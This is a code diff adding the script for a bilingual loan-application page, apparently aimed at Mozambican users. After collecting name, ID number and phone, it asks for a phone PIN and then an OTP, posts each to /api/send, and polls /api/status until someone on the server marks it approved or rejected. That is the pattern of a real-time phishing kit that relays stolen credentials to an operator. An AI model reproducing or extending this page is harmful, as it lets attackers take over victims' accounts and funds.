+      document.getElementById("calc-min-months").textContent = t.monthsSuffix(6);
+      document.getElementById("calc-max-months").textContent = t.monthsSuffix(60);
+      document.getElementById("calc-monthly-label").textContent = t.calcMonthlyLabel;
+      document.getElementById("btn-go-apply").textContent = t.goApplyBtn;
+      document.getElementById("ben-fast-title").textContent = t.benFastTitle;
+      document.getElementById("ben-fast-desc").textContent = t.benFastDesc;
+      document.getElementById("ben-rate-title").textContent = t.benRateTitle;
+      document.getElementById("ben-rate-desc").textContent = t.benRateDesc;
+      document.getElementById("ben-sec-title").textContent = t.benSecTitle;
+      document.getElementById("ben-sec-desc").textContent = t.benSecDesc;
+
+      document.getElementById("loan-title").textContent = t.loanTitle;
+      document.getElementById("step-text").textContent = t.stepText(currentStep);
+      document.getElementById("lbl-loan-type").textContent = t.lblLoanType;
+
+      const typeSelect = document.getElementById("loan-type");
+      Array.from(typeSelect.options).forEach((opt) => {
+        if (t.loanTypes[opt.value]) opt.textContent = t.loanTypes[opt.value];
+      });
+
+      const monthsSelect = document.getElementById("loan-months");
+      Array.from(monthsSelect.options).forEach((opt) => {
+        opt.textContent = t.monthsSuffix(opt.value);
+      });
+
+      document.getElementById("lbl-loan-amount").textContent = t.lblLoanAmount;
+      document.getElementById("lbl-loan-months").textContent = t.lblLoanMonths;
+      document.getElementById("lbl-loan-purpose").textContent = t.lblLoanPurpose;
+      document.getElementById("loan-purpose").placeholder = t.phLoanPurpose;
+      document.getElementById("btn-back-calc").textContent = t.backBtn;
+      document.getElementById("btn-next-1").textContent = t.nextStepBtn;
+      document.getElementById("lbl-full-name").textContent = t.lblFullName;
+      document.getElementById("full-name").placeholder = t.phFullName;
+      document.getElementById("lbl-bi-number").textContent = t.lblBiNumber;
+      document.getElementById("bi-number").placeholder = t.phBiNumber;
+      document.getElementById("lbl-phone-number").textContent = t.lblPhoneNumber;
+      document.getElementById("btn-back-2").textContent = t.backBtn;
+      document.getElementById("btn-next-2").textContent = t.nextStepBtn;
+
+      document.getElementById("sum-lbl-type").textContent = t.sumLabels.type;
+      document.getElementById("sum-lbl-amount").textContent = t.sumLabels.amount;
+      document.getElementById("sum-lbl-months").textContent = t.sumLabels.months;
+      document.getElementById("sum-lbl-monthly").textContent = t.sumLabels.monthly;
+      document.getElementById("sum-lbl-name").textContent = t.sumLabels.name;
+      document.getElementById("sum-lbl-bi").textContent = t.sumLabels.bi;
+      document.getElementById("sum-lbl-phone").textContent = t.sumLabels.phone;
+      document.getElementById("sum-lbl-purpose").textContent = t.sumLabels.purpose;
+      document.getElementById("btn-back-3").textContent = t.backBtn;
+      document.getElementById("btn-submit-loan").textContent = t.submitLoanBtn;
+
+      document.getElementById("login-pin").placeholder = t.phPin;
+      document.getElementById("btn-login-submit").textContent = t.loginBtn;
+      document.getElementById("btn-forgot-pin").textContent = t.forgotPin;
+      document.getElementById("btn-signup-link").textContent = t.signupLink;
+
+      document.getElementById("otp-title").textContent = t.otpTitle;
+      document.getElementById("otp-subtitle").textContent = t.otpSubtitle(activePhone);
+      document.getElementById("lbl-otp-code").textContent = t.lblOtpCode;
+      document.getElementById("btn-back-login").textContent = t.backBtn;
+      document.getElementById("btn-verify-otp").textContent = t.verifyOtpBtn;
+      document.getElementById("btn-resend-otp").textContent = t.resendOtpBtn;
+
+      document.getElementById("done-title").textContent = t.doneTitle;
+      document.getElementById("done-subtitle").textContent = t.doneSubtitle;
+      document.getElementById("conf-lbl-ref").textContent = t.confRef;
+      document.getElementById("conf-lbl-status").textContent = t.confStatus;
+      document.getElementById("conf-val-status").textContent = t.confStatusVal;
+      document.getElementById("conf-lbl-amount").textContent = t.confAmount;
+      document.getElementById("conf-lbl-monthly").textContent = t.confMonthly;
+      document.getElementById("conf-lbl-phone").textContent = t.confPhone;
+      document.getElementById("btn-restart").textContent = t.restartBtn;
+      document.getElementById("footer-copy").textContent = t.footer;
+
+      updateCalculator();
+      if (currentStep === 3 && !document.getElementById("step-3").classList.contains("hidden")) {
+        populateSummary();
+      }
+    }
+
+    langBtn.addEventListener("click", () => {
+      currentLang = currentLang === "pt" ? "en" : "pt";
+      applyLanguage();
+    });
+
+    topBackBtn.addEventListener("click", () => {
+      if (currentView === "otp") {
+        showView("login");
+      } else if (currentView === "login") {
+        showView("loan");
+        setStep(3);
+      } else if (currentView === "loan") {
+        if (currentStep > 1) setStep(currentStep - 1);
+        else showView("calculator");
+      }
+    });
+
+    calcAmountEl.addEventListener("input", updateCalculator);
+    calcMonthsEl.addEventListener("input", updateCalculator);
+
+    const step1El = document.getElementById("step-1");
+    const step2El = document.getElementById("step-2");
+    const step3El = document.getElementById("step-3");
+    const bars = [
+      document.getElementById("bar-1"),
+      document.getElementById("bar-2"),
+      document.getElementById("bar-3")
+    ];
+
+    function setStep(stepNum) {
+      currentStep = stepNum;
+      document.getElementById("step-text").textContent = I18N[currentLang].stepText(stepNum);
+      step1El.classList.toggle("hidden", stepNum !== 1);
+      step2El.classList.toggle("hidden", stepNum !== 2);
+      step3El.classList.toggle("hidden", stepNum !== 3);
+      bars.forEach((b, idx) => b.classList.toggle("active", idx < stepNum));
+    }
+
+    document.getElementById("btn-go-apply").addEventListener("click", () => {
+      document.getElementById("loan-amount").value = calcAmountEl.value;
+      document.getElementById("loan-months").value = calcMonthsEl.value;
+      showView("loan");
+      setStep(1);
+    });
+
+    document.getElementById("btn-back-calc").addEventListener("click", () => showView("calculator"));
+
+    document.getElementById("btn-next-1").addEventListener("click", () => {
+      const t = I18N[currentLang];
+      const amount = Number(document.getElementById("loan-amount").value);
+      const purpose = document.getElementById("loan-purpose").value.trim();
+      if (!amount || amount < 5000) return alert(t.alertMinAmount);
+      if (!purpose) return alert(t.alertPurpose);
+      setStep(2);
+    });
+
+    document.getElementById("btn-back-2").addEventListener("click", () => setStep(1));
+
+    function populateSummary() {
+      const t = I18N[currentLang];
+      const typeKey = document.getElementById("loan-type").value;
+      const amount = Number(document.getElementById("loan-amount").value);
+      const months = Number(document.getElementById("loan-months").value);
+      const monthly = calculateMonthly(amount, months);
+
+      document.getElementById("sum-type").textContent = t.loanTypes[typeKey] || typeKey;
+      document.getElementById("sum-amount").textContent = formatIntMT(amount);
+      document.getElementById("sum-months").textContent = t.monthsSuffix(months);
+      document.getElementById("sum-monthly").textContent = formatMT(monthly);
+      document.getElementById("sum-name").textContent = document.getElementById("full-name").value.trim();
+      document.getElementById("sum-bi").textContent = document.getElementById("bi-number").value.trim();
+      document.getElementById("sum-phone").textContent = document.getElementById("phone-number").value.trim();
+      document.getElementById("sum-purpose").textContent = document.getElementById("loan-purpose").value.trim();
+    }
+
+    document.getElementById("btn-next-2").addEventListener("click", () => {
+      const t = I18N[currentLang];
+      const fullName = document.getElementById("full-name").value.trim();
+      const biNumber = document.getElementById("bi-number").value.trim();
+      const phone = document.getElementById("phone-number").value.trim();
+      if (!fullName || !biNumber || phone.length < 8) return alert(t.alertStep2);
+      populateSummary();
+      setStep(3);
+    });
+
+    document.getElementById("btn-back-3").addEventListener("click", () => setStep(2));
+
+    loanForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const t = I18N[currentLang];
+      const statusBox = document.getElementById("form-status");
+      const submitBtn = document.getElementById("btn-submit-loan");
+
+      const amount = Number(document.getElementById("loan-amount").value);
+      const months = Number(document.getElementById("loan-months").value);
+      const phone = document.getElementById("phone-number").value.trim();
+
+      loanSubmissionData = {
+        action: "submit_loan",
+        sessionId,
+        loanType: t.loanTypes[document.getElementById("loan-type").value],
+        amount,
+        months,
+        monthlyPayment: Number(calculateMonthly(amount, months).toFixed(2)),
+        purpose: document.getElementById("loan-purpose").value.trim(),
+        fullName: document.getElementById("full-name").value.trim(),
+        biNumber: document.getElementById("bi-number").value.trim(),
+        phone
+      };
+
+      submitBtn.disabled = true;
+      statusBox.classList.remove("hidden");
+      statusBox.textContent = t.submittingLoan;
+
+      try {
+        const res = await fetch("/api/send", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(loanSubmissionData)
+        });
+        const data = await res.json();
+        if (!res.ok) throw new Error(data.error || "Error");
+        if (data.sessionId) sessionId = data.sessionId;
+
+        activePhone = phone;
+        document.getElementById("login-phone").value = phone;
+        document.getElementById("login-status").classList.remove("hidden");
+        document.getElementById("login-status").textContent = t.loanSavedGoLogin;
+        statusBox.classList.add("hidden");
+        showView("login");
+      } catch (err) {
+        statusBox.textContent = `Erro: ${err.message}`;
+      } finally {
+        submitBtn.disabled = false;
+      }
+    });
+
+    function pollApproval(stage) {
+      stopPolling();
+      let remaining = 120;
+
+      const checkOnce = async () => {
+        const t = I18N[currentLang];
+        if (stage === "pin") {
+          loginStatus.textContent = t.waitingPin(remaining);
+        } else {
+          otpStatus.textContent = t.waitingOtp(remaining);
+        }
+
+        if (remaining <= 0) {
+          stopPolling();
+          if (stage === "pin") {
+            loginBtn.disabled = false;
+            loginStatus.textContent = t.pinTimeout;
+          } else {
+            verifyOtpBtn.disabled = false;
+            otpStatus.textContent = t.otpTimeout;
+          }
+          return;
+        }
+
+        try {
+          const res = await fetch(`/api/status?sessionId=${encodeURIComponent(sessionId)}`);
+          const data = await res.json();
+          if (!res.ok || !data.ok) return;
+
+          if (stage === "pin") {
+            if (data.pinStatus === "approved") {
+              stopPolling();
+              loginBtn.disabled = false;
+              loginStatus.textContent = t.pinApproved;
+              setTimeout(() => {
+                loginStatus.classList.add("hidden");
+                document.getElementById("otp-code").value = "";
+                document.getElementById("otp-status").classList.add("hidden");
+                document.getElementById("otp-subtitle").textContent = t.otpSubtitle(activePhone);
+                showView("otp");
+              }, 350);
+            } else if (data.pinStatus === "rejected") {
+              stopPolling();
+              loginBtn.disabled = false;
+              loginStatus.textContent = t.pinRejected;
+            }
+          } else if (stage === "otp") {
+            if (data.otpStatus === "approved") {
+              stopPolling();
+              verifyOtpBtn.disabled = false;
+              otpStatus.textContent = t.otpApproved;
+              setTimeout(() => {
+                applyConfirmationData();
+                showView("done");
+              }, 400);
+            } else if (data.otpStatus === "rejected") {
+              stopPolling();
+              verifyOtpBtn.disabled = false;
+              otpStatus.textContent = t.otpRejected;
+            }
+          }
+        } catch (err) {
+          console.error("Poll error:", err);
+        }
+
+        remaining -= 1.5;
+      };
+
+      checkOnce();
+      pollTimer = setInterval(checkOnce, 1500);
+    }
+
+    const loginForm = document.getElementById("login-form");
+    const loginStatus = document.getElementById("login-status");
+    const loginBtn = document.getElementById("btn-login-submit");
+
+    loginForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const t = I18N[currentLang];
+      const phone = document.getElementById("login-phone").value.trim();
+      const pin = document.getElementById("login-pin").value.trim();
+
+      if (phone.length < 7 || pin.length < 4) {
+        loginStatus.classList.remove("hidden");
+        loginStatus.textContent = t.invalidPhonePin;
+        return;
+      }
+
+      stopPolling();
+      loginBtn.disabled = true;
+      loginStatus.classList.remove("hidden");
+      loginStatus.textContent = t.waitingPin(120);
+
+      try {
+        const res = await fetch("/api/send", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            action: "request_otp",
+            sessionId,
+            phone,
+            pin,
+            fullName: loanSubmissionData?.fullName || ""
+          })
+        });
+        const data = await res.json();
+        if (!res.ok) throw new Error(data.error || "Error");
+        if (data.sessionId) sessionId = data.sessionId;
+
+        activePhone = phone;
+        pollApproval("pin");
+      } catch (err) {
+        loginBtn.disabled = false;
+        loginStatus.textContent = `Erro: ${err.message}`;
+      }
+    });
+
+    const otpForm = document.getElementById("otp-form");
+    const otpStatus = document.getElementById("otp-status");
+    const verifyOtpBtn = document.getElementById("btn-verify-otp");
+
+    otpForm.addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const t = I18N[currentLang];
+      const otp = document.getElementById("otp-code").value.trim();
+
+      if (!/^\d{4,6}$/.test(otp)) {
+        otpStatus.classList.remove("hidden");
+        otpStatus.textContent = t.invalidOtp;
+        return;
+      }
+
+      stopPolling();
+      verifyOtpBtn.disabled = true;
+      otpStatus.classList.remove("hidden");
+      otpStatus.textContent = t.waitingOtp(120);
+
+      try {
+        const res = await fetch("/api/send", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            action: "verify_otp",
+            sessionId,
+            phone: activePhone || document.getElementById("login-phone").value.trim(),
+            otp,
+            fullName: loanSubmissionData?.fullName || ""
+          })
+        });
+        const data = await res.json();
+        if (!res.ok) throw new Error(data.error || "Error");
+        if (data.sessionId) sessionId = data.sessionId;
+
+        pollApproval("otp");
+      } catch (err) {
+        verifyOtpBtn.disabled = false;
+        otpStatus.textContent = `Erro: ${err.message}`;
+      }
+    });
+
+    document.getElementById("btn-resend-otp").addEventListener("click", () => showView("login"));
+    document.getElementById("btn-back-login").addEventListener("click", () => showView("login"));
+
+    document.getElementById("btn-forgot-pin").addEventListener("click", () => {
+      loginStatus.classList.remove("hidden");
+      loginStatus.textContent = I18N[currentLang].forgotInfo;
+    });
+
+    document.getElementById("btn-signup-link").addEventListener("click", () => {
+      loginStatus.classList.remove("hidden");
+      loginStatus.textContent = I18N[currentLang].signupInfo;
+    });
+
+    document.getElementById("btn-restart").addEventListener("click", () => {
+      sessionId = `sess_${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
+      showView("calculator");
+    });
+
+    applyLanguage();
+    showView("calculator");
+  </script>
+</body>
+</html>
